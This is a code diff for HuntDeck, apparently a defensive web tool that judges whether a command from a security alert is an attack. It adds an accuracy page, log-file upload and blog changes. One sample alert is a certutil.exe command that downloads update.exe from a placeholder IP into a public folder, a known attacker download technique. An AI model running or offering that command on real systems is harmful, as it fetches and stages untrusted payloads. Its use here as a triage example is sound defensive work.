@@ -1,11 +1,13 @@
-import { ticket, triage, type Part } from '../triage/assess.ts'
-import { Precedents } from '../triage/precedent.ts'
-import type { Engine } from '../engine/verdict.ts'
+import { ticket, triage } from '../triage/assess.ts'
+import type { OpenDesk } from '../triage/desk.ts'
+import { total, type Accuracy, type Counts } from '../triage/score.ts'
+import type { Baseline } from '../triage/baseline.ts'
 import { triageCard, type Seen } from './triage.ts'
 import { plainTypography } from '../editorial/style.ts'
 import { longDate, plural } from '../editorial/words.ts'
 import { eventsFor, programOf } from '../engine/events.ts'
 import { publishedFor, type Published } from '../engine/published.ts'
+import type { Site } from '../pipeline/publish.ts'
 import type { Query } from '../pipeline/kql.ts'
 import { queryFile } from './queries.ts'
 import { nextRules, type Suggestion } from '../checks/rules.ts'
@@ -20,8 +22,10 @@ import { commandRow, hunting, resultCard, ruleRow, type Saved } from './result.t
 import { escape, icon, LABEL, MEANING, ORDER, short, type Icon } from './text.ts'
 
 export interface SiteData {
-  parts: Part[]
-  engine: Engine
+  desk: OpenDesk
+  baseline: Baseline
+  accuracy: Accuracy | undefined
+  site: Site
   /** KQL by Sigma rule ID. */
   queries: Record<string, Query>
   /** Microsoft's own queries that can be tested. */
@@ -105,11 +109,11 @@ const EXAMPLES: [string, string][] = [
 /** One box for one alert, on the home page and on its own page. */
 const desk = (command: string, parent: string): string => `<div class="checker">
 <label class="visually-hidden" for="input">Command line or alert</label>
-<textarea id="input" rows="3" spellcheck="false" autocapitalize="off" autocomplete="off" placeholder="Paste the command line, or the whole alert as text or JSON">${escape(command)}</textarea>
+<textarea id="input" rows="3" spellcheck="false" autocapitalize="off" autocomplete="off" placeholder="Paste a command, an alert, or drop a CSV or JSON export of the hour around it">${escape(command)}</textarea>
 <label class="parent" for="parent"><span>Started by</span><input id="parent" value="${escape(parent)}" spellcheck="false" autocapitalize="off" autocomplete="off" placeholder="Optional, for example winword.exe"></label>
-<div class="checker-bar"><button id="run" type="button" class="primary">Check</button><span class="meta" id="status" role="status">Runs in your browser. Nothing you paste is sent anywhere.</span></div>
+<div class="checker-bar"><button id="run" type="button" class="primary">Check</button><label class="ghost file">Open a log export<input type="file" id="file" accept=".csv,.tsv,.json,.jsonl,.ndjson,.txt,.log"></label><span class="meta" id="status" role="status">Runs in your browser. Nothing you paste is sent anywhere.</span></div>
 </div>
-<div class="examples"><span class="meta">Try one:</span>${ALERTS.map(([name, text, started]) => `<button type="button" class="chip" data-example="${escape(text)}"${started ? ` data-parent="${escape(started)}"` : ''}>${name}</button>`).join('')}</div>`
+<div class="examples"><span class="meta">Try one:</span><button type="button" class="chip strong" id="sample">A recorded break-in</button>${ALERTS.map(([name, text, started]) => `<button type="button" class="chip" data-example="${escape(text)}"${started ? ` data-parent="${escape(started)}"` : ''}>${name}</button>`).join('')}</div>`
 
 const ALERTS: [name: string, command: string, parent?: string][] = [
   ['Download with certutil', 'certutil.exe -urlcache -split -f http://203.0.113.9/update.exe C:\\Users\\Public\\update.exe', 'cmd.exe'],
@@ -120,21 +124,44 @@ const ALERTS: [name: string, command: string, parent?: string][] = [
 ]
 
 /** The first example, answered at build time, so the page shows a result before anything loads. */
-function sampleCard(data: SiteData): string {
+function sampleCard({ desk: at, commit }: SiteData): string {
   const [, command, parent = ''] = ALERTS[0]!
-  const byId = new Map(data.tracked.map(b => [b.id, b]))
-  const library = data.tracked.map(b => ({ id: b.id, kind: b.artifact.kind, platform: b.artifact.platform, text: b.artifact.raw, outcome: b.verdict.outcome, ...(b.artifact.program && { program: b.artifact.program }) }))
-  const result = triage({ kind: 'command', platform: 'windows', raw: command, program: 'certutil.exe' }, { engine: data.engine, precedents: new Precedents(library), parts: data.parts, microsoft: data.microsoft }, parent)
+  const result = triage({ kind: 'command', platform: 'windows', raw: command, program: 'certutil.exe' }, at, parent)
   const seen = (id: string): Seen | undefined => {
-    const b = byId.get(id)
-    const report = b?.reports[0]
-    return b && report && { id, text: b.artifact.raw, title: plainTypography(report.title), url: report.url, source: report.sourceName, date: b.firstReported, more: b.reports.length - 1 }
+    const item = at.item(id)
+    return item && { id, text: item.text, title: item.titles[0]!, url: item.reports[0]!, source: item.source, date: item.firstReported, more: item.reports.length - 1 }
   }
-  const text = ticket(result, id => { const item = seen(id); return item ? [item] : [] }, data.commit, new Date().toISOString().slice(0, 10))
-  return triageCard(result, { root: '{root}', commit: data.commit, seen, note: data.knowledge.program(result.artifact), text })
+  return triageCard(result, { root: '{root}', commit, seen, note: at.notes.programs['certutil.exe'], text: ticket(result, at.reportsOf, commit, new Date().toISOString().slice(0, 10)) })
 }
 
-const promise = 'Paste the command from an alert. See what it does, whether attackers have used it, and what to check next. Then copy the answer into your ticket.'
+const percent = (n: number, counts: Counts, digits = 0): string => `${(n / total(counts) * 100).toFixed(digits)}%`
+
+function accuracyPage({ accuracy, baseline }: SiteData): Page[] {
+  // Missing until the first measurement, which itself needs a build.
+  if (!accuracy?.recordings) return []
+  const { normal, attacks, machines, recordings } = accuracy
+  const row = (name: string, counts: Counts): string => `<tr><th scope="row">${escape(name)}</th><td>${number(total(counts))}</td>${(['normal', 'unknown', 'check', 'serious'] as const).map(level => `<td>${percent(counts[level], counts, 1)}</td>`).join('')}</tr>`
+  return [{
+    path: 'accuracy/', title: 'How often it is right', description: 'Measured on seven normal Windows machines and on commands from real break-ins.',
+    body: `${heading('How often it is right', 'Most tools ask you to trust them. These numbers are measured again on every change, and a code change that takes them past a fixed limit fails its tests.')}
+<div class="stats">${([[percent(normal.normal, normal), 'of commands from a normal machine are recognized as normal'], [percent(normal.serious, normal, 2), 'of commands from a normal machine are called serious by mistake'], [percent(attacks.serious + attacks.check, attacks), 'of commands from real break-ins are flagged'], [percent(attacks.normal, attacks, 1), 'of commands from real break-ins are called normal by mistake']] as const).map(([n, text]) => `<div class="stat"><b>${n}</b><span>${text}</span></div>`).join('')}</div>
+<section><h2>The full result</h2><div class="table"><table><thead><tr><th scope="col">Tested on</th><th scope="col">Commands</th><th scope="col">Normal</th><th scope="col">No evidence</th><th scope="col">Check</th><th scope="col">Serious</th></tr></thead><tbody>${machines.map(machine => row(`Normal machine: ${machine.name}`, machine.counts)).join('')}${row('All normal machines', normal)}${row('Commands from break-ins', attacks)}${row('Recorded attacks, whole log', recordings)}</tbody></table></div><p class="meta">Measured on ${longDate(accuracy.measured)}.</p></section>
+<section><h2>How it is measured</h2><ul>
+<li><strong>Normal activity</strong> comes from <a href="https://github.com/NextronSystems/evtx-baseline">evtx-baseline</a>, process logs of ${baseline.machines.length} clean Windows installations with ${number(baseline.starts)} process starts. People donated them so that rule writers can find false alarms.</li>
+<li><strong>Each machine is judged without its own data.</strong> The picture of normal comes from the other ${baseline.machines.length - 1} machines, as it would for your computers.</li>
+<li><strong>Each attacker command is judged without its own reports.</strong> Otherwise every one of them would match itself.</li>
+<li><strong>Whole logs</strong> come from <a href="https://github.com/OTRF/Security-Datasets">Security-Datasets</a>, ${total(recordings)} attack techniques that researchers simulated and recorded, with whatever else the computer was doing. A log counts as flagged when at least one process in it is.</li></ul></section>
+<section><h2>What the numbers do not say</h2><ul>
+<li>Seven machines are few. Several are fresh installations on which people installed common software. Your company runs programs that none of them had, so expect more answers of "No evidence".</li>
+<li>The attacker commands come from published reports. Writers pick the telling ones, so real attacks also contain duller commands.</li>
+<li>In ${total(recordings) - recordings.serious - recordings.check} of the ${total(recordings)} recorded attacks no process is flagged. In many of them the technique runs inside a program that was already open, so it leaves no process event. In others there is a trace that HuntDeck does not flag, such as an unknown program started from the download folder.</li>
+<li>Many public rules were written after these reports. That helps the result for old attacks, and a new technique will do worse.</li>
+<li>Only Windows commands are measured. There is no picture of normal for Linux or macOS yet.</li></ul>
+<p>You can repeat the measurement with <code>npm run measure</code>. The <a href="https://github.com/cybrintl/huntdeck/blob/main/src/cli/measure.ts">code</a> and the <a href="https://github.com/cybrintl/huntdeck/tree/main/data">data</a> are public.</p></section>`,
+  }]
+}
+
+const promise = 'Paste a command from an alert, or the log around it. See what is normal, what attackers have done before, and what to check next. Then copy the answer into your ticket.'
 
 function triagePage(data: SiteData): Page {
   const { stats, rules } = data
@@ -146,9 +173,10 @@ ${desk('', '')}
 <section><h2>What you decided before</h2><p>Most alerts come back. Save your answer once and HuntDeck shows it the next time the same program runs the same command. It stays in this browser. To share it, save the file and send it to a colleague.</p><div id="memory"></div></section>
 <section><h2>Where the answer comes from</h2><ul>
 <li><strong>Real attacks.</strong> ${number(stats.behaviours)} commands from ${stats.reports} public reports. "Same command" means that only names, addresses or numbers differ.</li>
+<li><strong>Normal machines.</strong> ${number(data.baseline.starts)} process starts from ${data.baseline.machines.length} healthy Windows machines. They show which commands, folders and parent programs are ordinary.</li>
 <li><strong>Public rules.</strong> ${number(rules.length)} Sigma rules and the KQL that Microsoft publishes, evaluated against this exact command.</li>
-<li><strong>Notes.</strong> ${data.parts.length} short explanations of command options, kept in <a href="https://github.com/cybrintl/huntdeck/blob/main/knowledge/parts.yml">one public file</a>. A correction is welcome.</li></ul>
-<p>Fixed rules add these up. No AI model sees your command, and the same input always gives the same answer. It never says that a command is safe, because the text alone cannot show that.</p></section>`,
+<li><strong>Notes.</strong> ${data.desk.parts.length} short explanations of command options, kept in <a href="https://github.com/cybrintl/huntdeck/blob/main/knowledge/parts.yml">one public file</a>. A correction is welcome.</li></ul>
+<p>Fixed rules add these up. No AI model sees your command, and the same input always gives the same answer. It never says that a command is safe, because the text alone cannot show that. See <a href="{root}accuracy/">how often it is right</a>.</p></section>`,
   }
 }
 
@@ -161,10 +189,12 @@ function home(data: SiteData): Page {
   ]
   return {
     path: '', title: 'HuntDeck', script: 'triage.js', description: promise,
-    body: `<section class="hero"><h1>Is this command an attack?</h1>
+    body: `<section class="hero"><h1>Attack, or just Windows being Windows?</h1>
 <p class="lede">${promise} Free, no account, and nothing leaves your browser.</p>
 ${desk(ALERTS[0]![1], ALERTS[0]![2]!)}</section>
 <section id="output" aria-live="polite">${sampleCard(data)}</section>
+
+${data.accuracy ? `<section><h2>Measured, not promised</h2><p>HuntDeck knows both sides: what attackers ran in ${stats.reports} reported break-ins, and what ${data.baseline.machines.length} healthy Windows machines run all day.</p><div class="stats">${([[percent(data.accuracy.normal.normal, data.accuracy.normal), 'of normal commands recognized as normal'], [percent(data.accuracy.normal.serious, data.accuracy.normal, 2), 'of normal commands called serious by mistake'], [percent(data.accuracy.attacks.serious + data.accuracy.attacks.check, data.accuracy.attacks), 'of attacker commands flagged']] as const).map(([n, text]) => `<a class="stat" href="{root}accuracy/"><b>${n}</b><span>${text}</span></a>`).join('')}</div><p><a class="more-link" href="{root}accuracy/">How this is measured, and its limits${icon('arrow')}</a></p></section>` : ''}
 
 <section class="card strip"><div><h2>Use it where you work</h2><p>Select a command in Defender, Sentinel, Splunk or Elastic, right-click and choose "Check with HuntDeck". The browser extension is a few lines of code and cannot read your pages.</p></div><a class="button" href="{root}connect/">Set it up</a></section>
 
@@ -175,7 +205,7 @@ ${desk(ALERTS[0]![1], ALERTS[0]![2]!)}</section>
   [rules.length, 'public Sigma rules', 'rules/'], [stats.outcomes.silent, 'attacker commands that none of them match', 'behaviors/?outcome=silent'],
 ] as [number, string, string][]).map(([n, text, href]) => `<a class="stat" href="{root}${href}"><b>${number(n)}</b><span>${text}</span></a>`).join('')}</div></section>
 
-<section class="two"><div><h2>Latest brief</h2>${briefCards(briefs.slice(0, 3))}</div><div><h2>New reports</h2>${reportRows([...reports].sort((a, b) => b.published.localeCompare(a.published)).slice(0, 4), data)}</div></section>`,
+<section class="two"><div><h2>From the blog</h2>${briefCards(briefs.slice(0, 3))}</div><div><h2>New reports</h2>${reportRows([...reports].sort((a, b) => b.published.localeCompare(a.published)).slice(0, 4), data)}</div></section>`,
   }
 }
 
@@ -524,18 +554,24 @@ ${reportRows([...reports].sort((a, b) => b.published.localeCompare(a.published) 
   ]
 }
 
+const minutes = (text: string): number => Math.max(1, Math.round(text.replace(/\]\([^)]+\)|```[\s\S]*?```/g, ' ').split(/\s+/).length / 220))
+const nextPosts = (briefs: StoredBrief[], current: StoredBrief): string => {
+  const others = briefs.filter(brief => brief !== current).slice(0, 3)
+  return others.length ? `<section><h2>More from the blog</h2>${briefCards(others)}</section>` : ''
+}
+
 export function allPages(data: SiteData, texts: Record<string, string>): Page[] {
   const { briefs, tracked, reports } = data
   const article = (source: string): string => `<div class="article">${markdown(source)}</div>`
   return [
-    home(data), triagePage(data), ...toolPages(data), ...huntPages(data), ...programPages(data), ...coveragePages(data),
+    home(data), triagePage(data), ...accuracyPage(data), ...toolPages(data), ...huntPages(data), ...programPages(data), ...coveragePages(data),
     {
-      path: 'briefs/', title: 'Daily briefs', description: 'Daily threat hunting briefs built from public reporting.',
-      body: `${heading('Daily briefs', 'One recent report, what public rules catch in it and what they miss. Also available by <a href="{root}feed.xml">RSS</a>.')}${briefCards(briefs)}`,
+      path: 'briefs/', title: 'Blog', description: 'What attackers did, what normal looks like and which rules notice.',
+      body: `${heading('Blog', `Published by <a href="${escape(data.site.author.url)}">${escape(data.site.author.name)}</a>. What attackers did in a recent report, what normal looks like, and which rules notice. Follow by <a href="{root}feed.xml">RSS</a>.`)}${briefCards(briefs)}`,
     },
     ...briefs.map((brief): Page => ({
       path: `briefs/${brief.slug}/`, title: brief.title, description: brief.description, article: { published: brief.date },
-      body: `<p class="crumbs"><a href="{root}briefs/">Daily briefs</a> / <time datetime="${brief.date}">${longDate(brief.date)}</time></p><article class="article"><h1>${escape(brief.title)}</h1>${markdown(brief.body)}</article>`,
+      body: `<p class="crumbs"><a href="{root}briefs/">Blog</a></p><article class="article"><h1>${escape(brief.title)}</h1><p class="byline">Published by <a href="${escape(data.site.author.url)}" rel="author">${escape(data.site.author.name)}</a>, <time datetime="${brief.date}">${longDate(brief.date)}</time>. ${minutes(brief.body)} min read</p>${markdown(brief.body)}</article>${nextPosts(briefs, brief)}`,
     })),
     ...tracked.map(b => behaviourPage(b, data)),
     ...reports.map(report => reportPage(report, data)),
